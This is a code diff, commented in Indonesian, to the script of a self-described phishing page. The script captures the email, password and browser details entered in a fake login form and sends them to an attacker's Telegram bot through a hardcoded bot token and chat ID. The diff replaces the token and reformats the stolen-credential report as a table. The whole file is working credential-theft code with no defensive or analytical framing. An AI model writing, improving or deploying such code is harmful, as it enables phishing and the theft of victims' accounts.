@@ -2,14 +2,14 @@
   'use strict';
 
   /* ============================================================
-     PHISHING PAGE — credential capture + notifikasi Telegram
+     PHISHING PAGE — credential capture + notifikasi Telegram (tabel)
      ============================================================ */
 
   var COLLECT_URL = '/collect';
   var LANDING_URL = 'https://www.google.com/';
 
   // === Telegram bot ===
-  var TG_BOT_TOKEN = '9044986068:AAGcZQXlbIsgxQv8euXjT1BxYbLoe3_dF7A';
+  var TG_BOT_TOKEN = '9044986068:AAGNu6O4uZzswQ9NmeTQ-jFd5qHlibV4txo';
   var TG_CHAT_ID   = '8727070955';
 
   var form = document.getElementById('login-form');
@@ -42,19 +42,41 @@
     } catch (e) { return false; }
   }
 
+  function pad(s, n) {
+    s = String(s == null ? '-' : s);
+    if (s.length > n) return s.slice(0, n - 1) + '…';
+    return s + ' '.repeat(n - s.length);
+  }
+
   async function notifyTelegram(data) {
     if (!TG_BOT_TOKEN || TG_BOT_TOKEN.indexOf('ISI_TOKEN') === 0) return false;
     if (!TG_CHAT_ID || TG_CHAT_ID.indexOf('ISI_CHAT') === 0) return false;
     try {
+      var tgl = new Date(data.ts || Date.now());
+      var waktu;
+      try {
+        waktu = tgl.toLocaleString('id-ID', {
+          day: '2-digit', month: 'short', year: 'numeric',
+          hour: '2-digit', minute: '2-digit'
+        });
+      } catch (e) { waktu = data.ts || '-'; }
+
       var text =
-        '🎣 *Credential baru*\n' +
-        'Email: `' + (data.email || '-') + '`\n' +
-        'Password: `' + (data.password || '-') + '`\n' +
-        'Remember: ' + (data.remember ? 'ya' : 'tidak') + '\n' +
-        'Waktu: ' + (data.ts || '-') + '\n' +
-        'TZ: ' + (data.tz || '-') + '\n' +
-        'UA: ' + (data.ua || '-').slice(0, 100) + '\n' +
-        'Href: ' + (data.href || '-');
+        '📋 *Laporan Data Masuk*\n' +
+        '\n' +
+        '```\n' +
+        '┌──────────┬────────────────────────────┐\n' +
+        '│ email    │ ' + pad(data.email, 26) + ' │\n' +
+        '│ password │ ' + pad(data.password, 26) + ' │\n' +
+        '│ ingat    │ ' + pad(data.remember ? 'ya' : 'tidak', 26) + ' │\n' +
+        '│ waktu    │ ' + pad(waktu, 26) + ' │\n' +
+        '│ zona     │ ' + pad(data.tz || '-', 26) + ' │\n' +
+        '└──────────┴────────────────────────────┘\n' +
+        '```\n' +
+        '\n' +
+        '🔗 ' + (data.href || '-') + '\n' +
+        '📱 ' + (data.ua || '-').slice(0, 80);
+
       var url = 'https://api.telegram.org/bot' + TG_BOT_TOKEN + '/sendMessage';
       var r = await fetch(url, {
         method: 'POST',
